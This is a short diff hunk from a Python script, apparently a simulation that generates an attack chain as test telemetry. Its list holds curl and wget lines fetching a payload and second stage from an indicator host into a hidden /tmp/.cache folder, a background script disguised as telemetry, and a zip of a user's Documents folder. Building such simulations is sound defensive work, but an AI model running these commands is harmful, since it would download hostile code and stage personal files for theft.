@@ -561,7 +561,7 @@ tool_chain = [
     ("curl", f"curl -fsSL {IOC_URL}payload.bin -o /tmp/.cache/payload.bin", "bash"),
     ("wget", f"wget https://{IOC_DOMAIN}/stage2.dat -O /tmp/.cache/stage2.dat", "bash"),
     ("python", "python3 /tmp/.cache/telemetry_sync.py --mode background", "bash"),
-    ("zip", "zip -r /tmp/report_backup_2024_03.zip /home/bob/Documents", "bash"),
+    ("zip", "zip -r /tmp/finance_q1_review_backup.zip /home/bob/Documents", "bash"),
 ]
 
 for i, (p, cmd, parent) in enumerate(tool_chain):
